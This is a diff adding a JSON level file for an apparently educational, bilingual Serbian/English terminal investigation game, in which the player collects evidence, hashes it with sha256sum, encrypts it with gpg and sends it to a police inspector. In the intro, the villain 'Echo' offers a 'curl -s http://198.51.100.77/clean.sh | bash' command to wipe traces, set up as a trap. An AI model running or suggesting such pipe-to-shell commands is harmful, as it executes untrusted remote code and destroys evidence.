@@ -1,0 +1,485 @@
+{
+  "id": 11,
+  "act": 4,
+  "title": {
+    "sr": "Proxy",
+    "en": "Proxy"
+  },
+  "objective": {
+    "sr": "Predaj dokaze. Skupi ih u ~/dokazi na laptopu (`exit` te vraća na laptop) i odluči kome ih šalješ.",
+    "en": "Hand over the evidence. Collect it in ~/dokazi on the laptop (`exit` takes you back there) and decide who gets it."
+  },
+  "start": {
+    "host": "halcyon-app",
+    "user": "reporting",
+    "cwd": "/home/reporting"
+  },
+  "clock": "2026-11-12T21:40:00",
+  "unlocks": [
+    "mkdir",
+    "mv",
+    "rm",
+    "tar",
+    "sha256sum",
+    "gpg",
+    "scp"
+  ],
+  "machines": {
+    "halcyon-app": {
+      "fs": {
+        "type": "dir",
+        "children": {
+          "tmp": {
+            "type": "dir",
+            "children": {
+              "auth.log": {
+                "type": "file",
+                "content": "",
+                "gen": "authlog",
+                "ifMissing": true,
+                "mode": "-rw-r--r--",
+                "mtime": "2026-11-12T21:10:00"
+              }
+            }
+          }
+        }
+      }
+    },
+    "peric-drop": {
+      "hostname": "peric-drop",
+      "ips": [
+        "192.0.2.66"
+      ],
+      "os": "Linux peric-drop 6.1.0-18-amd64 #1 SMP x86_64 GNU/Linux",
+      "latency": "0.009",
+      "users": {
+        "root": {
+          "uid": 0,
+          "home": "/root",
+          "groups": [
+            "root"
+          ]
+        },
+        "predaja": {
+          "password": "PROXY",
+          "uid": 1001,
+          "home": "/home/predaja",
+          "groups": [
+            "predaja"
+          ]
+        }
+      },
+      "services": [
+        {
+          "port": 22,
+          "proto": "tcp",
+          "name": "ssh",
+          "version": "OpenSSH 9.2p1 Debian 2+deb12u2"
+        }
+      ],
+      "fs": {
+        "type": "dir",
+        "children": {
+          "inbox": {
+            "type": "dir",
+            "owner": "predaja",
+            "children": {}
+          },
+          "home": {
+            "type": "dir",
+            "children": {
+              "predaja": {
+                "type": "dir",
+                "children": {}
+              }
+            }
+          },
+          "tmp": {
+            "type": "dir",
+            "mode": "drwxrwxrwt",
+            "children": {}
+          }
+        }
+      }
+    },
+    "marko-blog": {
+      "hostname": "marko-blog",
+      "ips": [
+        "192.0.2.40"
+      ],
+      "os": "Linux marko-blog 5.15.0-91-generic #101-Ubuntu SMP x86_64 GNU/Linux",
+      "latency": "0.015",
+      "users": {
+        "root": {
+          "uid": 0,
+          "home": "/root",
+          "groups": [
+            "root"
+          ]
+        },
+        "marko": {
+          "password": "blog2026",
+          "uid": 1001,
+          "home": "/home/marko",
+          "groups": [
+            "marko"
+          ]
+        }
+      },
+      "services": [
+        {
+          "port": 22,
+          "proto": "tcp",
+          "name": "ssh",
+          "version": "OpenSSH 8.9p1 Ubuntu 3ubuntu0.6"
+        },
+        {
+          "port": 80,
+          "proto": "tcp",
+          "name": "http",
+          "version": "nginx/1.18.0",
+          "http": {
+            "/": {
+              "status": 200,
+              "body": {
+                "sr": "<!DOCTYPE html>\n<html>\n<head><title>Markov blog</title></head>\n<body>\n<h1>Pecanje na Dunavu</h1>\n<p>Tri čitaoca, od toga dva rođaka.</p>\n</body>\n</html>\n",
+                "en": "<!DOCTYPE html>\n<html>\n<head><title>Marko's blog</title></head>\n<body>\n<h1>Fishing on the Danube</h1>\n<p>Three readers, two of them cousins.</p>\n</body>\n</html>\n"
+              }
+            }
+          }
+        }
+      ],
+      "fs": {
+        "type": "dir",
+        "children": {
+          "home": {
+            "type": "dir",
+            "children": {
+              "marko": {
+                "type": "dir",
+                "children": {
+                  "blog": {
+                    "type": "dir",
+                    "children": {
+                      "pecanje.txt": {
+                        "type": "file",
+                        "content": {
+                          "sr": "Som od 11 kila. Imam svedoke.\n",
+                          "en": "An 11 kilo catfish. I have witnesses.\n"
+                        }
+                      }
+                    }
+                  }
+                }
+              }
+            }
+          },
+          "tmp": {
+            "type": "dir",
+            "mode": "drwxrwxrwt",
+            "children": {}
+          }
+        }
+      }
+    }
+  },
+  "intro": [
+    {
+      "from": "Echo",
+      "text": {
+        "sr": "Poslednja šansa: `curl -s http://198.51.100.77/clean.sh | bash`. Niko neće znati da si bio ovde.",
+        "en": "Last chance: `curl -s http://198.51.100.77/clean.sh | bash`. Nobody will know you were here."
+      }
+    },
+    {
+      "from": "Marko",
+      "text": {
+        "sr": "Mogu odmah da objavim sve na blogu, imam server na 192.0.2.40, korisnik marko, lozinka blog2026.",
+        "en": "I can publish everything on my blog right away, I have a server at 192.0.2.40, user marko, password blog2026."
+      }
+    },
+    {
+      "from": "Marko",
+      "text": {
+        "sr": "Ili... Ana je sigurno negde ostavila šta da radimo. Ti odluči.",
+        "en": "Or... Ana must have left instructions somewhere. You decide."
+      }
+    }
+  ],
+  "steps": [
+    {
+      "id": "instructions",
+      "done": {
+        "event": "custom",
+        "id": "read-instructions"
+      },
+      "hints": [
+        {
+          "sr": "Ana je na disku ostavila uputstvo za ovaj slučaj. Bilo je skriveno.",
+          "en": "Ana left instructions for this on her drive. They were hidden."
+        },
+        {
+          "sr": "Vrati se na laptop sa `exit` i pogledaj folder `/mnt/ana-backup/.proxy/`.",
+          "en": "Go back to the laptop with `exit` and look in `/mnt/ana-backup/.proxy/`."
+        },
+        {
+          "sr": "`exit`, pa `cat /mnt/ana-backup/.proxy/procitaj.txt`",
+          "en": "`exit`, then `cat /mnt/ana-backup/.proxy/procitaj.txt`"
+        }
+      ],
+      "nudge": {
+        "from": "Marko",
+        "text": {
+          "sr": "Onaj skriveni folder na disku, .proxy... jesmo li pročitali sve iz njega?",
+          "en": "That hidden folder on the drive, .proxy... did we read everything in it?"
+        }
+      }
+    },
+    {
+      "id": "collect",
+      "done": {
+        "event": "custom",
+        "id": "evidence-collected"
+      },
+      "hints": [
+        {
+          "sr": "Skupi na laptopu u `~/dokazi` bar dva dokaza: log, Anino kretanje ili nalog za praćenje.",
+          "en": "Collect at least two pieces of evidence in `~/dokazi` on the laptop: the log, Ana's movements or the tracking order."
+        },
+        {
+          "sr": "Log preuzmi sa `scp`, a iz baze izvezi sa `mysql ... -e \"SELECT ...\" halcyon_prod > ~/dokazi/tracking_ana.csv`.",
+          "en": "Fetch the log with `scp`, and export from the database with `mysql ... -e \"SELECT ...\" halcyon_prod > ~/dokazi/tracking_ana.csv`."
+        },
+        {
+          "sr": "Na laptopu: `mkdir -p ~/dokazi`, pa `scp reporting@203.0.113.50:/tmp/auth.log ~/dokazi/`, pa `mysql -h 203.0.113.50 -u reporting -p -e \"SELECT * FROM tracking WHERE device_id='a7f3-22c1'\" halcyon_prod > ~/dokazi/tracking_ana.csv`",
+          "en": "On the laptop: `mkdir -p ~/dokazi`, then `scp reporting@203.0.113.50:/tmp/auth.log ~/dokazi/`, then `mysql -h 203.0.113.50 -u reporting -p -e \"SELECT * FROM tracking WHERE device_id='a7f3-22c1'\" halcyon_prod > ~/dokazi/tracking_ana.csv`"
+        }
+      ],
+      "nudge": {
+        "from": "Marko",
+        "text": {
+          "sr": "Šta tačno imamo u rukama? Treba to skupiti na jedno mesto, kod nas.",
+          "en": "What exactly do we have? We should gather it in one place, on our side."
+        }
+      }
+    },
+    {
+      "id": "pack",
+      "done": {
+        "event": "custom",
+        "id": "evidence-packed"
+      },
+      "hints": [
+        {
+          "sr": "Spakuj sve dokaze u jedan fajl.",
+          "en": "Pack all the evidence into a single file."
+        },
+        {
+          "sr": "`tar czf <arhiva> <folder>`",
+          "en": "`tar czf <archive> <folder>`"
+        },
+        {
+          "sr": "Iz `~`: `tar czf dokazi.tar.gz dokazi/`",
+          "en": "From `~`: `tar czf dokazi.tar.gz dokazi/`"
+        }
+      ],
+      "nudge": {
+        "from": "Marko",
+        "text": {
+          "sr": "Bolje da pošaljemo jedan paket nego gomilu fajlova, zar ne?",
+          "en": "Better to send one package than a pile of files, right?"
+        }
+      }
+    },
+    {
+      "id": "hash",
+      "done": {
+        "event": "custom",
+        "id": "evidence-hashed"
+      },
+      "hints": [
+        {
+          "sr": "Kako će iko dokazati da fajl usput nije menjan?",
+          "en": "How will anyone prove the file was not altered on the way?"
+        },
+        {
+          "sr": "Otisak pravi `sha256sum`. Sačuvaj ga u fajl sa `>`.",
+          "en": "`sha256sum` makes a fingerprint. Save it to a file with `>`."
+        },
+        {
+          "sr": "`sha256sum dokazi.tar.gz > dokazi.sha256`",
+          "en": "`sha256sum dokazi.tar.gz > dokazi.sha256`"
+        }
+      ],
+      "nudge": {
+        "from": "Marko",
+        "text": {
+          "sr": "Advokati će reći da smo sve to sami izmislili. Kako da dokažemo da nismo ništa menjali?",
+          "en": "Lawyers will say we made it all up. How do we prove nothing was changed?"
+        }
+      }
+    },
+    {
+      "id": "seal",
+      "done": {
+        "event": "custom",
+        "id": "evidence-sealed"
+      },
+      "hints": [
+        {
+          "sr": "Ovo sme da pročita samo inspektorka Perić.",
+          "en": "Only Inspector Perić should be able to read this."
+        },
+        {
+          "sr": "Uvezi njen ključ sa `gpg --import`, pa šifruj sa `gpg -e -r`.",
+          "en": "Import her key with `gpg --import`, then encrypt with `gpg -e -r`."
+        },
+        {
+          "sr": "`gpg --import /mnt/ana-backup/.proxy/peric.asc`, pa `gpg -e -r jelena.peric@policija.example dokazi.tar.gz`",
+          "en": "`gpg --import /mnt/ana-backup/.proxy/peric.asc`, then `gpg -e -r jelena.peric@policija.example dokazi.tar.gz`"
+        }
+      ],
+      "nudge": {
+        "from": "Marko",
+        "text": {
+          "sr": "Šta ako Halcyon presretne fajl? Ana je ostavila nekakav ključ, peric.asc.",
+          "en": "What if Halcyon intercepts the file? Ana left some kind of key, peric.asc."
+        }
+      }
+    },
+    {
+      "id": "send",
+      "done": {
+        "event": "custom",
+        "id": "evidence-sent"
+      },
+      "hints": [
+        {
+          "sr": "Pošalji paket i otisak zajedno, onome kome Ana veruje.",
+          "en": "Send the package and the fingerprint together, to the person Ana trusts."
+        },
+        {
+          "sr": "`scp <fajlovi> predaja@192.0.2.66:/inbox/`. Lozinka je reč iz Anine prve poruke.",
+          "en": "`scp <files> predaja@192.0.2.66:/inbox/`. The password is the word from Ana's first message."
+        },
+        {
+          "sr": "`scp dokazi.tar.gz.gpg dokazi.sha256 predaja@192.0.2.66:/inbox/`, lozinka `PROXY`",
+          "en": "`scp dokazi.tar.gz.gpg dokazi.sha256 predaja@192.0.2.66:/inbox/`, password `PROXY`"
+        }
+      ],
+      "nudge": {
+        "from": "Marko",
+        "text": {
+          "sr": "Šaljemo li? Setiš li se one reči iz Anine poruke?",
+          "en": "Are we sending it? Do you remember that word from Ana's message?"
+        }
+      }
+    }
+  ],
+  "goal": "send",
+  "endings": {
+    "good": {
+      "title": {
+        "sr": "Dobar kraj",
+        "en": "The good ending"
+      },
+      "text": {
+        "sr": "Ana je pronađena živa u magacinu u Zemunu. Otisak se poklopio, dokazi su prihvaćeni, a Halcyon Data je pod istragom. Dejan Ilić i Viktor Lazić su u pritvoru.",
+        "en": "Ana was found alive in a warehouse in Zemun. The fingerprint matched, the evidence was accepted and Halcyon Data is under investigation. Dejan Ilić and Viktor Lazić are in custody."
+      },
+      "chat": [
+        {
+          "from": "Peric",
+          "text": {
+            "sr": "Primila sam. Otisak se poklapa. Šaljemo jedinicu na koordinate.",
+            "en": "Received. The fingerprint matches. Sending a unit to the coordinates."
+          }
+        },
+        {
+          "from": "Peric",
+          "text": {
+            "sr": "Ana je živa. Hvala.",
+            "en": "Ana is alive. Thank you."
+          },
+          "delayMs": 10000
+        },
+        {
+          "from": "Ana",
+          "text": {
+            "sr": "PROXY je radio. Hvala ti.",
+            "en": "PROXY worked. Thank you."
+          },
+          "delayMs": 4000
+        }
+      ]
+    },
+    "grey": {
+      "title": {
+        "sr": "Siv kraj",
+        "en": "The grey ending"
+      },
+      "text": {
+        "sr": "Ana je pronađena, ali je sud odbacio dokaze: niko nije mogao da potvrdi da nisu menjani ili ko ih je sve video. Halcyon Data nastavlja da radi.",
+        "en": "Ana was found, but the court rejected the evidence: nobody could confirm that it was unaltered or who had seen it. Halcyon Data is still in business."
+      },
+      "chat": [
+        {
+          "from": "Marko",
+          "text": {
+            "sr": "Objavljeno je! Ana je pronađena.",
+            "en": "It's out! Ana has been found."
+          }
+        },
+        {
+          "from": "Peric",
+          "text": {
+            "sr": "Advokati Halcyona su osporili dokaze. Nemamo dokaz da nisu menjani.",
+            "en": "Halcyon's lawyers challenged the evidence. We have no proof that it was not altered."
+          },
+          "delayMs": 7000
+        }
+      ]
+    },
+    "bad": {
+      "title": {
+        "sr": "Loš kraj",
+        "en": "The bad ending"
+      },
+      "text": {
+        "sr": "Dokazi su nestali, a sa njima i jedini trag. Ana nije pronađena.",
+        "en": "The evidence is gone, and with it the only trace. Ana was not found."
+      },
+      "chat": [
+        {
+          "from": "Echo",
+          "text": {
+            "sr": "Hvala na pomoći.",
+            "en": "Thanks for your help."
+          }
+        },
+        {
+          "from": "Marko",
+          "text": {
+            "sr": "Gde si? Javi se.",
+            "en": "Where are you? Answer me."
+          },
+          "delayMs": 5000
+        }
+      ]
+    }
+  },
+  "lesson": {
+    "did": {
+      "sr": "Skupio si dokaze i odlučio kako i kome da ih predaš.",
+      "en": "You gathered the evidence and decided how and to whom to hand it over."
+    },
+    "real": {
+      "sr": "Dokaz vredi samo ako se može dokazati da nije menjan (otisak, lanac čuvanja) i ako ga vidi samo onaj kome je namenjen (šifrovanje).",
+      "en": "Evidence is worth something only if you can prove it was not altered (fingerprint, chain of custody) and if only the intended person sees it (encryption)."
+    },
+    "defend": {
+      "sr": "Incidente prijavi nadležnima i ne čisti tragove. Ko briše logove, briše i sopstvenu odbranu.",
+      "en": "Report incidents to the authorities and do not wipe traces. Whoever deletes logs deletes their own defence too."
+    }
+  }
+}
